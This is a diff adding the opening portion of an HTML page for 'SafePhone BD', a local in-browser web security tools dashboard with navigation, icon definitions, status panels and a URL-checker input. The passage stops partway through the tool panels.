@@ -1,0 +1,1748 @@
+<!DOCTYPE html>
+<!--
+  Copyright (c) 2026 DARK IBRAHIM. All rights reserved.
+  Project: SafePhone BD.
+  License: Proprietary - See LICENSE.
+  Unauthorized redistribution and commercial use are prohibited.
+-->
+
+<html lang="bn">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>SafePhone BD — Web Security Tools</title>
+<meta name="description" content="SafePhone BD web security tools by DARK IBRAHIM. URL, header, certificate, DNS, source code, hash and file checks run locally in your browser.">
+<meta name="theme-color" content="#0b0c0d">
+<meta name="author" content="DARK IBRAHIM">
+<meta name="copyright" content="Copyright (c) 2026 DARK IBRAHIM. All rights reserved. License: CUSTOM-PROPRIETARY. © DARK IBRAHIM — All Rights Reserved.">
+<meta name="application-name" content="SafePhone BD">
+<meta name="referrer" content="no-referrer">
+<meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' 'wasm-unsafe-eval'; worker-src 'self' blob:; style-src 'self'; img-src 'self' data:; connect-src 'self' https://cloudflare-dns.com https://dns.google; object-src 'none'; base-uri 'none'; form-action 'none'">
+<link rel="manifest" href="manifest.webmanifest">
+<link rel="icon" href="icons/favicon.ico" sizes="16x16 32x32 48x48">
+<link rel="icon" type="image/png" sizes="32x32" href="icons/favicon-32.png">
+<link rel="icon" type="image/png" sizes="16x16" href="icons/favicon-16.png">
+<link rel="apple-touch-icon" sizes="180x180" href="icons/apple-touch-icon.png">
+<link rel="stylesheet" href="styles.css">
+</head>
+<body>
+<a class="skip-link" href="#main" data-i18n2="skipToMain"></a>
+<!-- Phase 38 premium: original inline SVG icon library (one stroke weight). -->
+<svg width="0" height="0" style="position:absolute" aria-hidden="true">
+  <defs>
+    <symbol id="i-dashboard" viewBox="0 0 24 24"><rect x="3" y="3" width="8" height="8" rx="1.5"/><rect x="13" y="3" width="8" height="5" rx="1.5"/><rect x="13" y="10" width="8" height="11" rx="1.5"/><rect x="3" y="13" width="8" height="8" rx="1.5"/></symbol>
+    <symbol id="i-tools" viewBox="0 0 24 24"><path d="M14.5 6.5a4 4 0 0 1 5.2-3.8l-2.6 2.6 1 2.4 2.4 1a4 4 0 0 1-5.2 3.8L7 21a2.1 2.1 0 0 1-3-3l8.3-8.3a4 4 0 0 1 2.2-3.2Z"/></symbol>
+    <symbol id="i-shield" viewBox="0 0 24 24"><path d="M12 3l7 3v5c0 4.5-3 8.2-7 10-4-1.8-7-5.5-7-10V6l7-3Z"/><path d="m9 12 2 2 4-4"/></symbol>
+    <symbol id="i-globe" viewBox="0 0 24 24"><circle cx="12" cy="12" r="9"/><path d="M3 12h18M12 3c2.5 2.6 3.8 5.7 3.8 9S14.5 18.4 12 21c-2.5-2.6-3.8-5.7-3.8-9S9.5 5.6 12 3Z"/></symbol>
+    <symbol id="i-code" viewBox="0 0 24 24"><path d="m8 7-5 5 5 5M16 7l5 5-5 5"/></symbol>
+    <symbol id="i-file" viewBox="0 0 24 24"><path d="M6 3h8l4 4v14H6Z"/><path d="M14 3v4h4"/></symbol>
+    <symbol id="i-radar" viewBox="0 0 24 24"><circle cx="12" cy="12" r="9"/><circle cx="12" cy="12" r="4.5"/><path d="M12 12 18 6"/><circle cx="12" cy="12" r="1" fill="currentColor"/></symbol>
+    <symbol id="i-soc" viewBox="0 0 24 24"><path d="M3 12h4l2.5-6 4 12L16 12h5"/></symbol>
+    <symbol id="i-building" viewBox="0 0 24 24"><path d="M4 21V5a2 2 0 0 1 2-2h8a2 2 0 0 1 2 2v16M16 9h3a1 1 0 0 1 1 1v11M2 21h20"/><path d="M8 7h2m-2 4h2m-2 4h2"/></symbol>
+    <symbol id="i-key" viewBox="0 0 24 24"><circle cx="8" cy="14" r="4.5"/><path d="m11.2 10.8 8.3-8.3M17 5l3 3M14.5 7.5l2.5 2.5"/></symbol>
+    <symbol id="i-search" viewBox="0 0 24 24"><circle cx="11" cy="11" r="7"/><path d="m20 20-3.8-3.8"/></symbol>
+    <symbol id="i-bell" viewBox="0 0 24 24"><path d="M6 9a6 6 0 0 1 12 0c0 5 2 6 2 6H4s2-1 2-6"/><path d="M10 20a2.2 2.2 0 0 0 4 0"/></symbol>
+    <symbol id="i-user" viewBox="0 0 24 24"><circle cx="12" cy="8" r="4"/><path d="M4 21c1.5-3.5 4.5-5 8-5s6.5 1.5 8 5"/></symbol>
+    <symbol id="i-menu" viewBox="0 0 24 24"><path d="M4 7h16M4 12h16M4 17h16"/></symbol>
+    <symbol id="i-collapse" viewBox="0 0 24 24"><path d="M14 6l-6 6 6 6"/></symbol>
+    <symbol id="i-bolt" viewBox="0 0 24 24"><path d="M13 2 4 14h6l-1 8 9-12h-6l1-8Z"/></symbol>
+    <symbol id="i-warn" viewBox="0 0 24 24"><path d="M12 3 2 20h20L12 3Z"/><path d="M12 10v5M12 18h.01"/></symbol>
+    <symbol id="i-lock" viewBox="0 0 24 24"><rect x="5" y="11" width="14" height="9" rx="2"/><path d="M8 11V8a4 4 0 0 1 8 0v3"/></symbol>
+    <symbol id="i-more" viewBox="0 0 24 24"><circle cx="5" cy="12" r="1.6" fill="currentColor"/><circle cx="12" cy="12" r="1.6" fill="currentColor"/><circle cx="19" cy="12" r="1.6" fill="currentColor"/></symbol>
+    <symbol id="i-bug" viewBox="0 0 24 24"><ellipse cx="12" cy="14" rx="5" ry="6"/><path d="M12 8V5M8 6l2 2M16 6l-2 2M7 12H3M7 17l-3 2M17 12h4M17 17l3 2M12 9v11"/></symbol>
+    <symbol id="i-gear" viewBox="0 0 24 24"><circle cx="12" cy="12" r="3.2"/><path d="M12 2.8v3M12 18.2v3M2.8 12h3M18.2 12h3M5.5 5.5l2.1 2.1M16.4 16.4l2.1 2.1M18.5 5.5l-2.1 2.1M7.6 16.4l-2.1 2.1"/></symbol>
+    <symbol id="i-chev" viewBox="0 0 24 24"><path d="m9 5 7 7-7 7"/></symbol>
+    <symbol id="i-check" viewBox="0 0 24 24"><path d="m4.5 12.5 5 5L19.5 7"/></symbol>
+    <symbol id="i-share" viewBox="0 0 24 24"><circle cx="6" cy="12" r="2.6"/><circle cx="18" cy="5.5" r="2.6"/><circle cx="18" cy="18.5" r="2.6"/><path d="m8.3 10.8 7.4-4M8.3 13.2l7.4 4"/></symbol>
+    <symbol id="i-download" viewBox="0 0 24 24"><path d="M12 3v12m0 0 4.5-4.5M12 15 7.5 10.5M4 20h16"/></symbol>
+    <symbol id="i-info" viewBox="0 0 24 24"><circle cx="12" cy="12" r="9"/><path d="M12 11v5M12 8h.01"/></symbol>
+    <symbol id="i-wifi" viewBox="0 0 24 24"><path d="M2.5 9a15 15 0 0 1 19 0M5.5 12.5a10.5 10.5 0 0 1 13 0M8.6 16a6 6 0 0 1 6.8 0"/><circle cx="12" cy="19.4" r="1.3" fill="currentColor"/></symbol>
+    <symbol id="i-star" viewBox="0 0 24 24"><path d="m12 3.5 2.6 5.3 5.9.9-4.3 4.1 1 5.8-5.2-2.7-5.2 2.7 1-5.8L3.5 9.7l5.9-.9L12 3.5Z"/></symbol>
+    <symbol id="i-id-card" viewBox="0 0 24 24"><rect x="3" y="5" width="18" height="14" rx="2"/><circle cx="8.5" cy="11" r="2"/><path d="M5.8 16.5c.7-1.4 4.7-1.4 5.4 0M14.5 9.5H18M14.5 13H18"/></symbol>
+    <symbol id="i-facebook" viewBox="0 0 24 24"><path d="M14 21v-6.5h2.2l.4-2.7H14V10c0-.8.3-1.3 1.4-1.3h1.4V6.3c-.3 0-1.1-.1-2-.1-2 0-3.3 1.2-3.3 3.4v2.2H9.3v2.7h2.2V21H14Z"/></symbol>
+    <symbol id="i-telegram" viewBox="0 0 24 24"><path d="M21 4 3.6 10.8c-.8.3-.8 1.5.1 1.8l4.3 1.4 1.7 5.2c.3.8 1.3 1 1.9.4l2.4-2.3 4.3 3.2c.7.5 1.7.1 1.9-.7L22.4 6c.2-1.1-.7-2-1.4-2Z"/><path d="M8 14 20.4 5.6 10.6 15.4l-.4 3.4"/></symbol>
+    <symbol id="i-git" viewBox="0 0 24 24"><circle cx="6" cy="6" r="2.4"/><circle cx="6" cy="18" r="2.4"/><circle cx="18" cy="8" r="2.4"/><path d="M6 8.4v7.2M18 10.4c0 4-5 3.4-8.6 5"/></symbol>
+    <symbol id="i-external" viewBox="0 0 24 24"><path d="M14 4h6v6M20 4 11 13M9 5H6a2 2 0 0 0-2 2v11a2 2 0 0 0 2 2h11a2 2 0 0 0 2-2v-3"/></symbol>
+    <symbol id="i-report" viewBox="0 0 24 24"><path d="M6 3h12v18H6Z"/><path d="M9 8h6M9 12h6M9 16h4"/></symbol>
+  </defs>
+</svg>
+<div class="shell" id="shell">
+  <aside class="sidebar" id="sidebar" aria-label="SafePhone BD">
+    <div class="sidebar-brand">
+      <span class="brand-mark" aria-hidden="true"><svg viewBox="302 220 420 584"><path class="s-silver" d="M572,240 L410.93,240 L322.74,447.87 L562.74,615.87 L538.93,672 L356,672 L356,784 L613.07,784 L701.26,576.13 L461.26,408.13 L485.07,352 L516,352 Z"/><path class="s-red" d="M596,240 L668,240 L668,352 L540,352 Z"/></svg></span>
+      <div class="brand-text">
+        <h1 class="brand-name">SafePhone BD</h1>
+        <p class="brand-by">Cyber Security Platform</p><p class="brand-by brand-owner" data-i18n2="brandBy"></p>
+      </div>
+      <button id="sidebarToggle" aria-label="Collapse or expand sidebar" type="button" class="btn btn-icon sidebar-toggle"
+        data-i18n2-aria="collapseSidebar" aria-expanded="true">
+        <svg class="icon" aria-hidden="true"><use href="#i-collapse"></use></svg>
+      </button>
+    </div>
+    <nav class="side-nav" aria-label="SafePhone BD">
+      <button type="button" class="side-item" data-nav="dashboard" aria-current="page" aria-label="Dashboard" data-i18n2-aria="navDashboard">
+        <svg class="icon" aria-hidden="true"><use href="#i-dashboard"></use></svg>
+        <span class="side-label" data-i18n2="navDashboard"></span>
+      </button>
+      <button type="button" class="side-item" data-nav="tools" aria-label="Tools" data-i18n2-aria="navTools">
+        <svg class="icon" aria-hidden="true"><use href="#i-tools"></use></svg>
+        <span class="side-label" data-i18n2="navTools"></span>
+        <span class="side-count" aria-hidden="true">31</span>
+      </button>
+      <p class="side-section" data-i18n2="navWorkspace"></p>
+      <button type="button" class="side-item" data-primary-tool="source" aria-label="Universal Scanner" data-i18n2-aria="navScanner"><svg class="icon" aria-hidden="true"><use href="#i-radar"></use></svg><span class="side-label" data-i18n2="navScanner"></span></button>
+      <button type="button" class="side-item" data-scroll-target="analyzerOverview" aria-label="Language Analyzers" data-i18n2-aria="navAnalyzers"><svg class="icon" aria-hidden="true"><use href="#i-code"></use></svg><span class="side-label" data-i18n2="navAnalyzers"></span><span class="side-count">16</span></button>
+      <button type="button" class="side-item" data-primary-tool="cloud" aria-label="Infrastructure" data-i18n2-aria="navInfra"><svg class="icon" aria-hidden="true"><use href="#i-building"></use></svg><span class="side-label" data-i18n2="navInfra"></span><span class="side-count">196</span></button>
+      <button type="button" class="side-item" data-primary-tool="intel" aria-label="Threat Intelligence" data-i18n2-aria="navIntelShort"><svg class="icon" aria-hidden="true"><use href="#i-radar"></use></svg><span class="side-label" data-i18n2="navIntelShort"></span></button>
+      <button type="button" class="side-item" data-primary-tool="priority" aria-label="Findings and Priority" data-i18n2-aria="navFindings"><svg class="icon" aria-hidden="true"><use href="#i-bug"></use></svg><span class="side-label" data-i18n2="navFindings"></span></button>
+      <button type="button" class="side-item" data-primary-tool="report" aria-label="Reports" data-i18n2-aria="navReports"><svg class="icon" aria-hidden="true"><use href="#i-report"></use></svg><span class="side-label" data-i18n2="navReports"></span></button>
+      <button type="button" class="side-item" data-scroll-target="historyPanel" aria-label="Scan History" data-i18n2-aria="navHistory"><svg class="icon" aria-hidden="true"><use href="#i-soc"></use></svg><span class="side-label" data-i18n2="navHistory"></span></button>
+      <button type="button" class="side-item" data-scroll-target="systemStatus" aria-label="System Status" data-i18n2-aria="navSystem"><svg class="icon" aria-hidden="true"><use href="#i-shield"></use></svg><span class="side-label" data-i18n2="navSystem"></span></button>
+      <p class="side-section" data-i18n2="navSectionOps"></p><div id="sideAreas" class="side-areas"></div>
+    </nav>
+    <div class="side-extra">
+      <button type="button" class="side-item" id="sideOfflineBtn" data-i18n2-aria="navOffline" aria-label="Offline capabilities"><svg class="icon" aria-hidden="true"><use href="#i-shield"></use></svg><span class="side-label" data-i18n2="navOffline"></span><span class="side-count" id="sideConnState" aria-hidden="true"></span></button>
+      <button type="button" class="side-item" id="sideDeveloperBtn" data-i18n2-aria="devTitle" aria-label="Developer Profile"><svg class="icon" aria-hidden="true"><use href="#i-id-card"></use></svg><span class="side-label" data-i18n2="navDeveloper"></span></button>
+      <button type="button" class="side-item" id="sideSettingsBtn" data-i18n2-aria="settingsTitle" aria-label="Settings"><svg class="icon" aria-hidden="true"><use href="#i-gear"></use></svg><span class="side-label" data-i18n2="settingsTitle"></span></button>
+      <button type="button" class="side-item" id="sideAuthBtn" data-i18n2-aria="authTitle" aria-label="Local Account"><svg class="icon" aria-hidden="true"><use href="#i-user"></use></svg><span class="side-label" data-i18n2="authTitle"></span></button>
+    </div>
+    <div class="sidebar-foot">
+      <label class="org-label" for="orgSelector" data-i18n2="orgSelector"></label>
+      <select id="orgSelector" class="org-selector"></select>
+      <p class="note org-note" data-i18n2="orgContextNote"></p>
+      <div class="user-card"><img src="icons/icon-192.png" alt="" width="38" height="38"><div><strong>DARK IBRAHIM</strong><span data-i18n2="localUser"></span></div></div>
+      <p class="version-note"><span class="status-dot dot-ok" aria-hidden="true"></span><span data-i18n2="versionLocal"></span></p>
+    </div>
+  </aside>
+  <div class="drawer-scrim" id="drawerScrim" hidden></div>
+  <div class="main-col">
+    <header class="topbar">
+      <button id="menuBtn" aria-label="Open menu" type="button" class="btn btn-icon menu-btn"
+        data-i18n2-aria="openMenu" aria-expanded="false" aria-controls="sidebar">
+        <svg class="icon" aria-hidden="true"><use href="#i-menu"></use></svg>
+      </button>
+      <div class="topbar-brand">
+        <span class="brand-mark brand-sm" aria-hidden="true"><svg viewBox="302 220 420 584"><path class="s-silver" d="M572,240 L410.93,240 L322.74,447.87 L562.74,615.87 L538.93,672 L356,672 L356,784 L613.07,784 L701.26,576.13 L461.26,408.13 L485.07,352 L516,352 Z"/><path class="s-red" d="M596,240 L668,240 L668,352 L540,352 Z"/></svg></span><span>SafePhone BD</span>
+      </div>
+      <div class="topbar-context">
+        <p class="context-kicker" data-i18n2="contextLocal"></p>
+        <p class="context-title" id="contextTitle" data-i18n2="navDashboard"></p>
+      </div>
+      <button id="searchToggle" aria-label="Search" type="button" class="btn btn-icon search-toggle"
+        data-i18n2-aria="shellSearchLabel" aria-expanded="false">
+        <svg class="icon" aria-hidden="true"><use href="#i-search"></use></svg>
+      </button>
+      <div class="global-search">
+        <svg class="icon search-icon" aria-hidden="true"><use href="#i-search"></use></svg>
+        <label class="visually-hidden" for="globalSearch" data-i18n2="shellSearchLabel"></label>
+        <input id="globalSearch" type="search" autocomplete="off" role="combobox"
+          aria-expanded="false" aria-controls="globalSearchResults" aria-autocomplete="list">
+        <kbd class="search-kbd" aria-hidden="true">Ctrl K</kbd><div id="globalSearchResults" class="dropdown search-results" role="listbox" hidden></div>
+      </div>
+      <button type="button" id="connPill" class="local-pill conn-pill" data-i18n2-aria="connPillAria" aria-label="Connectivity status"><span class="status-dot dot-neutral" id="connDot" aria-hidden="true"></span><span id="connLabel">Local Mode</span></button>
+      <div class="topbar-actions">
+        <button id="installBtn" type="button" class="ghost" hidden data-i18n2="installApp"></button>
+        <div class="menu-wrap">
+          <button id="notifBtn" aria-label="Notifications" type="button" class="btn btn-icon" data-i18n2-aria="notifications"
+            aria-expanded="false" aria-controls="notifMenu">
+            <svg class="icon" aria-hidden="true"><use href="#i-bell"></use></svg>
+            <span id="notifBadge" class="notif-badge" hidden></span>
+          </button>
+          <div id="notifMenu" class="dropdown menu-dropdown" role="menu" hidden></div>
+        </div>
+        <div class="menu-wrap">
+          <button id="profileBtn" aria-label="Profile" type="button" class="btn btn-icon" data-i18n2-aria="profile"
+            aria-expanded="false" aria-controls="profileMenu">
+            <svg class="icon" aria-hidden="true"><use href="#i-user"></use></svg>
+          </button>
+          <div id="profileMenu" class="dropdown menu-dropdown" role="menu" hidden></div>
+        </div>
+        <button id="langToggle" type="button">English</button>
+      </div>
+    </header>
+    <div class="wrap">
+  <p class="tagline shell-tagline" data-i18n="tagline"></p>
+  <p id="updateNote" class="note warn" role="status" hidden></p>
+
+  <main id="main" tabindex="-1">
+    <section id="view-dashboard">
+      <div class="page-head">
+        <div>
+          <h2 class="page-title" data-i18n2="dashboardTitle"></h2>
+          <p class="page-sub" data-i18n2="dashboardIntro"></p>
+        </div>
+        <span class="mode-pill"><span class="status-dot dot-ok" aria-hidden="true"></span><span data-i18n2="contextLocal"></span></span>
+      </div>
+      <section class="hero-banner overview-band" aria-label="SafePhone BD">
+        <div class="overview-copy">
+          <p class="overview-kicker" data-i18n2="overviewKicker"></p>
+          <h3 class="overview-title" data-i18n2="overviewTitle"></h3>
+          <p class="overview-sub" data-i18n2="overviewSub"></p>
+          <p class="overview-workflow"><strong data-i18n2="workflowTitle"></strong><span data-i18n2="workflowSteps"></span></p>
+          <p class="hero-updated"><span data-i18n2="heroLastUpdated"></span>: <span id="heroUpdated"></span></p>
+        </div>
+        <div class="overview-actions">
+          <button type="button" class="btn btn-hero-primary" data-quick="source" aria-label="Start Universal Scan" data-i18n2-aria="startUniversal"><svg class="icon" aria-hidden="true"><use href="#i-radar"></use></svg><span data-i18n2="startUniversal"></span></button>
+          <button type="button" class="btn btn-hero-ghost" data-quick="report" aria-label="View reports" data-i18n2-aria="viewReports"><svg class="icon" aria-hidden="true"><use href="#i-report"></use></svg><span data-i18n2="viewReports"></span></button>
+          <dl class="overview-facts">
+            <div><dt>31</dt><dd data-i18n2="navTools"></dd></div>
+            <div><dt>16</dt><dd data-i18n2="navAnalyzers"></dd></div>
+            <div><dt>196</dt><dd data-i18n2="navInfra"></dd></div>
+          </dl>
+        </div>
+      </section>
+      <div id="metricStrip" class="metric-cards" aria-live="polite"></div>
+      <div class="command-grid">
+        <section class="panel panel-posture" aria-labelledby="postureHeading">
+          <div class="panel-head"><h3 id="postureHeading" data-i18n2="postureTitle"></h3></div>
+          <div class="posture-body">
+            <div id="postureRing" class="posture-ring" role="img"></div>
+            <div class="posture-side">
+              <p id="postureVerdict" class="posture-verdict" aria-live="polite"></p>
+              <p class="posture-scale">/ 100</p>
+            </div>
+          </div>
+          <p class="panel-note" data-i18n2="postureNote"></p>
+        </section>
+        <section class="panel panel-severity" aria-labelledby="severityHeading">
+          <div class="panel-head"><h3 id="severityHeading" data-i18n2="riskDistribution"></h3><span class="panel-chip" data-i18n2="sessionData"></span></div>
+          <div id="riskChart" class="donut-wrap"></div>
+          <div id="sessionSummary" class="panel-note" aria-live="polite"></div>
+        </section>
+        <section class="panel panel-trend" aria-labelledby="trendHeading">
+          <div class="panel-head"><h3 id="trendHeading" data-i18n2="trendTitle"></h3><span class="panel-chip" data-i18n2="sessionData"></span></div>
+          <div id="trendBox" class="trend-box"></div>
+        </section>
+        <aside class="panel panel-ops" id="systemStatus" aria-labelledby="opsHeading">
+          <div class="panel-head"><h3 id="opsHeading" data-i18n2="opsTitle"></h3></div>
+          <div id="healthBox"></div>
+          <h4 class="rail-heading" data-i18n2="recentEvents"></h4>
+          <div id="recentEventsBox"></div>
+        </aside>
+        <section class="panel panel-activity" aria-labelledby="activityHeading">
+          <div class="panel-head"><h3 id="activityHeading" data-i18n2="scanActivity"></h3></div>
+          <div id="activityBox"></div>
+        </section>
+        <section class="panel panel-commands" aria-labelledby="commandsHeading">
+          <div class="panel-head"><h3 id="commandsHeading" data-i18n2="quickActions"></h3></div>
+          <div class="quick-grid">
+            <button type="button" class="quick-action" data-quick="url" data-i18n2-aria="toolUrl" aria-label="toolUrl"><svg class="icon" aria-hidden="true"><use href="#i-globe"></use></svg><span data-i18n2="toolUrl"></span></button>
+            <button type="button" class="quick-action" data-quick="file" data-i18n2-aria="toolFile" aria-label="toolFile"><svg class="icon" aria-hidden="true"><use href="#i-file"></use></svg><span data-i18n2="toolFile"></span></button>
+            <button type="button" class="quick-action" data-quick="source" data-i18n2-aria="toolSource" aria-label="toolSource"><svg class="icon" aria-hidden="true"><use href="#i-code"></use></svg><span data-i18n2="toolSource"></span></button>
+            <button type="button" class="quick-action" data-quick="network" data-i18n2-aria="toolNetwork" aria-label="toolNetwork"><svg class="icon" aria-hidden="true"><use href="#i-radar"></use></svg><span data-i18n2="toolNetwork"></span></button>
+            <button type="button" class="quick-action" data-quick="forensics" data-i18n2-aria="toolForensics" aria-label="toolForensics"><svg class="icon" aria-hidden="true"><use href="#i-search"></use></svg><span data-i18n2="toolForensics"></span></button>
+            <button type="button" class="quick-action" data-quick="intel" data-i18n2-aria="toolIntel" aria-label="toolIntel"><svg class="icon" aria-hidden="true"><use href="#i-radar"></use></svg><span data-i18n2="toolIntel"></span></button>
+          </div>
+        </section>
+        <section class="panel panel-enterprise" aria-labelledby="enterpriseHeading">
+          <div class="enterprise-art" aria-hidden="true"><span class="brand-mark" aria-hidden="true"><svg viewBox="302 220 420 584"><path class="s-silver" d="M572,240 L410.93,240 L322.74,447.87 L562.74,615.87 L538.93,672 L356,672 L356,784 L613.07,784 L701.26,576.13 L461.26,408.13 L485.07,352 L516,352 Z"/><path class="s-red" d="M596,240 L668,240 L668,352 L540,352 Z"/></svg></span></div>
+          <h3 id="enterpriseHeading" data-i18n2="enterpriseTitle"></h3>
+          <p data-i18n2="enterpriseDesc"></p>
+          <button type="button" class="btn btn-hero-primary" data-quick="enterprise" data-i18n2-aria="enterpriseOpen" aria-label="enterpriseOpen"><span data-i18n2="enterpriseOpen"></span><span aria-hidden="true">→</span></button>
+        </section>
+        <section class="panel panel-findings" aria-labelledby="findingsHeading">
+          <div class="panel-head">
+            <h3 id="findingsHeading" data-i18n2="findingsTableTitle"></h3>
+            <div class="filter-group" role="group" aria-label="Severity filter">
+              <button type="button" class="filter-chip" data-sev-filter="all" aria-pressed="true" data-i18n2="bandAll"></button>
+              <button type="button" class="filter-chip" data-sev-filter="crit" aria-pressed="false" data-i18n2="filterCritHigh"></button>
+              <button type="button" class="filter-chip" data-sev-filter="med" aria-pressed="false" data-i18n2="filterMedium"></button>
+              <button type="button" class="filter-chip" data-sev-filter="low" aria-pressed="false" data-i18n2="filterLowInfo"></button>
+            </div>
+          </div>
+          <div id="findingsTableBox"></div>
+        </section>
+      </div>
+      <section class="panel analyzer-overview" id="analyzerOverview" aria-labelledby="analyzerHeading">
+        <div class="panel-head"><h3 id="analyzerHeading" data-i18n2="analyzerTitle"></h3><p class="panel-note" data-i18n2="analyzerNote"></p></div>
+        <div id="analyzerTable" class="analyzer-table-wrap"></div>
+      </section>
+      <section class="panel status-board" aria-labelledby="moduleStatusHeading">
+        <div class="panel-head">
+          <h3 id="moduleStatusHeading" data-i18n2="moduleStatusTitle"></h3>
+          <p class="panel-note" data-i18n2="moduleStatusNote"></p>
+        </div>
+        <div class="status-rows">
+      <section class="status-row">
+        <h2 data-i18n2="priorityTitle"></h2>
+        <div id="queueSummary" aria-live="polite"></div>
+        <button id="openQueueBtn" type="button" class="ghost" data-i18n2="openQueue"></button>
+      </section>
+      <section class="status-row">
+        <h2 data-i18n2="intelTitle"></h2>
+        <div id="intelSummary" aria-live="polite"></div>
+        <button id="openIntelBtn" type="button" class="ghost" data-i18n2="intelOpen"></button>
+      </section>
+      <section class="status-row">
+        <h2 data-i18n2="apiTitle"></h2>
+        <div id="apiSummary" aria-live="polite"></div>
+        <button id="openApiBtn" type="button" class="ghost" data-i18n2="open"></button>
+      </section>
+      <section class="status-row">
+        <h2 data-i18n2="forensicsTitle"></h2>
+        <div id="forensicsSummary" aria-live="polite"></div>
+        <button id="openForensicsBtn" type="button" class="ghost" data-i18n2="open"></button>
+      </section>
+      <section class="status-row">
+        <h2 data-i18n2="supplyTitle"></h2>
+        <div id="supplySummary" aria-live="polite"></div>
+        <button id="openSupplyBtn" type="button" class="ghost" data-i18n2="open"></button>
+      </section>
+      <section class="status-row">
+        <h2 data-i18n2="pluginsTitle"></h2>
+        <div id="pluginsSummary" aria-live="polite"></div>
+        <button id="openPluginsBtn" type="button" class="ghost" data-i18n2="open"></button>
+      </section>
+      <section class="status-row">
+        <h2 data-i18n2="toolRisk"></h2>
+        <div id="riskSummary" aria-live="polite"></div>
+        <button id="openRiskBtn" type="button" class="ghost" data-i18n2="open"></button>
+      </section>
+      <section class="status-row">
+        <h2 data-i18n2="toolResearch"></h2>
+        <div id="researchSummary" aria-live="polite"></div>
+        <button id="openResearchBtn" type="button" class="ghost" data-i18n2="open"></button>
+      </section>
+      <section class="status-row">
+        <h2 data-i18n2="toolSoc"></h2>
+        <div id="socSummary" aria-live="polite"></div>
+        <button id="openSocBtn" type="button" class="ghost" data-i18n2="open"></button>
+      </section>
+      <section class="status-row">
+        <h2 data-i18n2="toolIdentity"></h2>
+        <div id="identitySummary" aria-live="polite"></div>
+        <button id="openIdentityBtn" type="button" class="ghost" data-i18n2="open"></button>
+      </section>
+      <section class="status-row">
+        <h2 data-i18n2="toolCrypto"></h2>
+        <div id="cryptoSummary" aria-live="polite"></div>
+        <button id="openCryptoBtn" type="button" class="ghost" data-i18n2="open"></button>
+      </section>
+      <section class="status-row">
+        <h2 data-i18n2="toolNetwork"></h2>
+        <div id="networkSummary" aria-live="polite"></div>
+        <button id="openNetworkBtn" type="button" class="ghost" data-i18n2="open"></button>
+      </section>
+      <section class="status-row">
+        <h2 data-i18n2="toolMalware"></h2>
+        <div id="malwareSummary" aria-live="polite"></div>
+        <button id="openMalwareBtn" type="button" class="ghost" data-i18n2="open"></button>
+      </section>
+      <section class="status-row">
+        <h2 data-i18n2="toolCloud"></h2>
+        <div id="cloudSummary" aria-live="polite"></div>
+        <button id="openCloudBtn" type="button" class="ghost" data-i18n2="open"></button>
+      </section>
+      <section class="status-row">
+        <h2 data-i18n2="toolAutomation"></h2>
+        <div id="automationSummary" aria-live="polite"></div>
+        <button id="openAutomationBtn" type="button" class="ghost" data-i18n2="open"></button>
+      </section>
+      <section class="status-row">
+        <h2 data-i18n2="toolSecIntel"></h2>
+        <div id="secIntelSummary" aria-live="polite"></div>
+        <button id="openSecIntelBtn" type="button" class="ghost" data-i18n2="open"></button>
+      </section>
+      <section class="status-row">
+        <h2 data-i18n2="toolLab"></h2>
+        <div id="labSummary" aria-live="polite"></div>
+        <button id="openLabBtn" type="button" class="ghost" data-i18n2="open"></button>
+      </section>
+      <section class="status-row">
+        <h2 data-i18n2="toolDevws"></h2>
+        <div id="devwsDashSummary" aria-live="polite"></div>
+        <button id="openDevwsBtn" type="button" class="ghost" data-i18n2="open"></button>
+      </section>
+      <section class="status-row">
+        <h2 data-i18n2="toolRelease"></h2>
+        <div id="releaseDashSummary" aria-live="polite"></div>
+        <button id="openReleaseBtn" type="button" class="ghost" data-i18n2="open"></button>
+      </section>
+      <section class="status-row">
+        <h2 data-i18n2="toolEnterprise"></h2>
+        <div id="enterpriseDashSummary" aria-live="polite"></div>
+        <button id="openEnterpriseBtn" type="button" class="ghost" data-i18n2="open"></button>
+      </section>
+        </div>
+      </section>
+      <section class="panel tools-index" id="toolsIndex">
+        <div class="panel-head">
+          <h3 data-i18n2="toolsTitle"></h3>
+          <p class="panel-note" data-i18n2="toolsIndexNote"></p>
+        </div>
+        <div id="toolCenterStats" class="tool-center-stats" aria-live="polite"></div>
+        <div class="tool-search">
+          <label for="toolSearch" data-i18n2="toolSearchLabel"></label>
+          <input id="toolSearch" type="search" autocomplete="off">
+          <p class="note" data-i18n2="toolSearchHint"></p>
+        </div>
+        <div id="toolViewChips" class="tool-filter-row" role="group" aria-label="Tool filter"></div>
+        <div id="toolAreaChips" class="tool-filter-row tool-area-chips" role="group" aria-label="Category"></div>
+        <div id="toolPinned" class="tool-pinned"></div>
+        <div id="toolGrid"></div>
+        <p id="toolNoResults" class="no-results" role="status" hidden data-i18n2="noToolResults"></p>
+      </section>
+      <div class="dash-foot-grid">
+      <section class="panel" id="historyPanel">
+        <div class="panel-head"><h3 data-i18n2="historyTitle"></h3></div>
+        <div id="historyBox"></div>
+        <p class="note" data-i18n2="historyNote"></p>
+        <button id="clearHistoryBtn" type="button" class="ghost" data-i18n2="clearHistory"></button>
+      </section>
+      <section class="panel">
+        <div class="panel-head"><h3 data-i18n2="platformTitle"></h3></div>
+        <p data-i18n2="platformInfo"></p>
+        <p class="note" data-i18n="androidNote"></p>
+        <h2 data-i18n2="privacyTitle"></h2>
+        <p data-i18n2="privacyInfo"></p>
+        <button id="clearAllDataBtn" type="button" class="ghost" data-i18n2="clearAllData"></button>
+        <p class="note" id="clearAllDataNote" aria-live="polite"></p>
+      </section>
+      </div>
+    </section>
+
+    <section id="view-tool" hidden>
+      <nav class="breadcrumbs" aria-label="breadcrumb">
+        <button id="backBtn" type="button" class="ghost" data-i18n2="back"></button>
+        <span aria-hidden="true">/</span>
+        <span id="breadcrumbArea"></span>
+        <span aria-hidden="true">/</span>
+        <span id="breadcrumbTool" aria-current="page"></span>
+      </nav>
+
+      <section class="panel module-panel tool-panel" id="panel-url">
+        <h2 data-i18n2="toolUrl"></h2>
+        <label for="urlInput" data-i18n="urlLabel"></label>
+        <textarea id="urlInput" rows="3" autocomplete="off" spellcheck="false" placeholder="http://bkash-offer.xyz/login"></textarea>
+        <button id="urlBtn" type="button" class="primary" data-i18n="check"></button>
+        <p class="note" data-i18n="privacy"></p>
+      </section>
+
+      <section class="panel module-panel tool-panel" id="panel-headers" hidden>
+        <h2 data-i18n2="toolHeaders"></h2>
